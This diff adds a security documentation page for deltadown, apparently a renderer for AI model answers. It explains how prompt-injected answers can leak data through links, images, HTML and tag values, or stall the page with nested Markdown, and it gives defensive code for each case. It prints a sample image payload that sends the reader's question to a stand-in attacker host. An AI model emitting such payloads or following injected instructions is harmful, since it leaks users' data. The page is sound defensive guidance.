@@ -1,0 +1,226 @@
+---
+title: Security
+description: What an answer can do to your page and your readers, what deltadown does about it, and what is left to you.
+---
+
+An answer is text from strangers. The model writes it, but a web page, a file or a mail that the model has read can tell it what to write. This is what an attacker can try, and what happens without any settings:
+
+| In the answer | Attack | Default of the components |
+| --- | --- | --- |
+| [A link](#links) | Runs a script, or leads to a false page | Scripts cannot run. Links to other sites are drawn |
+| [A picture](#pictures) | Sends data away without a click | Not loaded. Its text is shown |
+| [HTML](#html) | Adds scripts or forms to your page | Shown as text |
+| [Values of your tags](#tags) | Wrong or dangerous input for your component | Passed on as they are |
+| [Very long or nested text](#long-text) | Blocks the page, or stops it with an error | No limit |
+
+The components are `Markdown`, `StyledMarkdown`, and those of the packages for other frameworks and for React Native. If you [make an HTML string](#html-string) or [draw the tokens yourself](./renderer.mdx), none of these checks exist until you add them.
+
+## Links [#links]
+
+A link is drawn if its address begins with `http:`, `https:`, `mailto:` or `tel:`, or has no protocol. For all others, such as `javascript:`, only the text of the link is shown.
+
+Two risks remain:
+
+- **The text of a link can lie.** `[your bank](https://example.com)` is a valid link. `StyledMarkdown` shows the full address before it opens a link to another site. `Markdown` and the other packages open it at once.
+- **An address without a protocol passes.** `/logout` is a link to your own site, so a visit to an address must not change anything there. `//example.com` has no protocol either, but leads to another site, and `StyledMarkdown` does not ask about it.
+
+To be stricter, draw links with your own component. This one accepts only `https:` and the links of footnotes:
+
+```tsx twoslash
+import { type Components, Markdown } from '@deltadown/react';
+
+const components: Components = {
+  a: ({ href = '', title, children }) =>
+    /^(https:\/\/|#)/.test(href) ? (
+      <a href={href} title={title ?? href} target={href.startsWith('#') ? undefined : '_blank'} rel="noreferrer">
+        {children}
+      </a>
+    ) : (
+      <>{children}</>
+    ),
+};
+
+export const Answer = ({ text }: { text: string }) => <Markdown components={components}>{text}</Markdown>;
+```
+
+An `a` component replaces the question in `StyledMarkdown`, too. To keep the question and skip it for sites you know, use [`confirmLinks`](./ui.mdx#links).
+
+React Native opens links in the browser, the mail app or the phone app. Links without a protocol are text there, unless you set [`onLinkPress`](./reference/frameworks.mdx#react-native). Then your function gets them too.
+
+## Pictures [#pictures]
+
+A browser loads a picture without a click, and its address can carry data: `![](https://attacker.example/?q=what+the+reader+asked)`. The components therefore show only the alternative text.
+
+To show pictures, allow the servers that you run yourself:
+
+```tsx twoslash
+import { StyledMarkdown } from '@deltadown/react/ui';
+
+const ours = (url: string) => url.startsWith('https://images.example.com/');
+
+export const Answer = ({ text }: { text: string }) => <StyledMarkdown images={ours}>{text}</StyledMarkdown>;
+```
+
+Keep the slash at the end. Without it, `https://images.example.com.attacker.example` would pass.
+
+With `Markdown`, make the same check in an `img` component:
+
+```tsx twoslash
+import { type Components, Markdown } from '@deltadown/react';
+
+const components: Components = {
+  img: ({ src, alt, title }) =>
+    src?.startsWith('https://images.example.com/') ? <img src={src} alt={alt} title={title} /> : alt,
+};
+
+export const Answer = ({ text }: { text: string }) => <Markdown components={components}>{text}</Markdown>;
+```
+
+An `img` component replaces the check of `images` in `StyledMarkdown`, too. The other packages work the same way: a component for `img` turns pictures on, and it has to check the address. `img: 'img'` allows pictures from every server.
+
+A [Content Security Policy](https://developer.mozilla.org/docs/Web/HTTP/Guides/CSP) with `img-src 'self' https://images.example.com` is a second barrier for the whole page.
+
+## HTML [#html]
+
+The components show HTML as text. Only `<br>` becomes a line break, because models write it in tables.
+
+The setting `html` draws harmless elements such as `<details>` and `<sub>`. It leaves out scripts, styles, forms and all `on…` attributes, and links and pictures follow the rules above. The browser never gets the text as HTML. [The list of what stays](./extras.mdx#html) is in the guide for extras.
+
+[Remark and rehype plugins](./extras.mdx#plugins) can add any element. In their blocks, addresses are checked and pictures are off as well, but everything else a plugin makes is drawn. Use only plugins you trust.
+
+[Diagrams](./extras.mdx#diagrams) are shown as pictures, so nothing in them can run. [Formulas](./extras.mdx#formulas) cannot set links or load pictures, unless you turn on `trust` of KaTeX.
+
+### An HTML string [#html-string]
+
+Marked passes HTML on as it was written, and its links can start with `javascript:`. This is also true for the [HTML string you get with deltadown](./html.mdx). Clean the complete string after every update and before it reaches the page.
+
+The default settings of [DOMPurify](https://github.com/cure53/DOMPurify) remove scripts, but keep pictures and forms. List what Markdown needs, and nothing else:
+
+```ts
+import DOMPurify from 'dompurify';
+
+const settings = {
+  ALLOWED_TAGS: [
+    'a', 'blockquote', 'br', 'code', 'del', 'em', 'h1', 'h2', 'h3', 'h4', 'h5', 'h6', 'hr', 'input',
+    'li', 'ol', 'p', 'pre', 'strong', 'table', 'tbody', 'td', 'th', 'thead', 'tr', 'ul',
+  ],
+  ALLOWED_ATTR: ['align', 'checked', 'disabled', 'href', 'start', 'title', 'type'],
+};
+
+element.innerHTML = DOMPurify.sanitize(parser.parse(text) as string, settings);
+```
+
+If your code colors or formulas need `class`, add it. The answer can then use every class of your page. The [footnotes of deltadown](./reference/extension.mdx#output) also need the tags `div` and `sup` and the attribute `id`.
+
+## Values of your tags [#tags]
+
+The text and the attributes of a [tag](./tags.mdx) reach your component without a check. That includes addresses: the check for links does not look at them. Treat the values like input from a form that anyone can fill in.
+
+- **A key**, such as a ticker: look it up in your own list.
+- **An address**: check the protocol before it becomes an `href` or `src`.
+- **A text**: limit its length, and pass it on as text. React does that. In vanilla JavaScript use `textContent`, never `innerHTML`.
+- **An action**: ask the reader first. A tag must not buy, send or delete anything only because it appears.
+
+```tsx twoslash
+import { Markdown, type TagProps } from '@deltadown/react';
+
+const companies = new Map([['NVDA', 'NVIDIA'], ['AAPL', 'Apple']]);
+
+function Stock({ text, done }: TagProps) {
+  const name = companies.get(text);
+  if (!done || !name) return text;
+  return <a href={`/stocks/${text}`}>{name}</a>;
+}
+
+const tags = { stock: Stock };
+
+export const Answer = ({ text }: { text: string }) => <Markdown tags={tags}>{text}</Markdown>;
+```
+
+An attribute that the model leaves out is missing from `attributes`, although the type says `string`.
+
+## Long or malicious text [#long-text]
+
+Two kinds of text are hard for Marked, and so for deltadown. Models do not write them by themselves, but can be told to.
+
+- **Slow:** `**a *b** ` thousands of times in one paragraph. Twice the length takes about four times as long, and each write reads the paragraph again.
+- **An error:** a thousand or more `>` or `- ` in a row. Marked calls itself for each level, until it throws a `RangeError`.
+
+Limit the length of an answer first. Set `max_tokens` for the model, and stop adding text on the page at a length that your real answers never reach. This bounds the time. The error needs only about 2,000 characters, so catch it as well.
+
+In React, the error appears while the component renders, and without an error boundary it removes the whole page. Show the plain text in its place:
+
+```tsx twoslash
+import { Markdown } from '@deltadown/react';
+import { Component, type ReactNode } from 'react';
+
+class Fallback extends Component<{ text: string; children: ReactNode }> {
+  state = { failed: false };
+
+  static getDerivedStateFromError() {
+    return { failed: true };
+  }
+
+  render() {
+    return this.state.failed ? <pre>{this.props.text}</pre> : this.props.children;
+  }
+}
+
+export const Answer = ({ text, streaming }: { text: string; streaming: boolean }) => (
+  <Fallback text={text}>
+    <Markdown parseIncompleteMarkdown={streaming}>{text}</Markdown>
+  </Fallback>
+);
+```
+
+If you call `write` yourself, catch the error, [stop writing](./streaming.mdx#break) and show the plain text. In other frameworks, use their error boundary.
+
+## Parse in a worker [#worker]
+
+A length limit is enough for most applications. If an answer must never block the page, let a worker read the text. The page can stop it when it takes too long:
+
+```ts twoslash norun title="worker.ts"
+import { createIncrementalLexer } from 'deltadown';
+
+const stream = createIncrementalLexer();
+
+self.onmessage = ({ data }: MessageEvent<string>) => {
+  try {
+    self.postMessage(stream.write(data));
+  } catch {
+    self.postMessage(undefined); // Nested too deeply.
+  }
+};
+```
+
+```ts twoslash norun title="page.ts"
+import type { TokensList } from 'marked';
+declare function draw(tokens: TokensList): void;
+declare function stopped(): void;
+// ---cut---
+const worker = new Worker(new URL('./worker.ts', import.meta.url), { type: 'module' });
+let open = 0;
+let timer: ReturnType<typeof setTimeout> | undefined;
+
+export function write(piece: string) {
+  open++;
+  worker.postMessage(piece);
+  timer ??= setTimeout(stop, 2000);
+}
+
+worker.onmessage = ({ data }: MessageEvent<TokensList | undefined>) => {
+  clearTimeout(timer);
+  if (!data) return stop();
+  timer = --open ? setTimeout(stop, 2000) : undefined;
+  draw(data);
+};
+
+function stop() {
+  worker.terminate();
+  stopped(); // Show the plain text, and send no more pieces.
+}
+```
+
+Use one worker for each message. [`<Markdown tokens={tokens}>`](./react.mdx#tokens) can draw the result.
+
+A worker costs more than it saves for normal answers. `postMessage` copies all tokens with every update. Each copy is a new object, so the page draws [everything again](./concepts.mdx#unchanged), including what did not change.
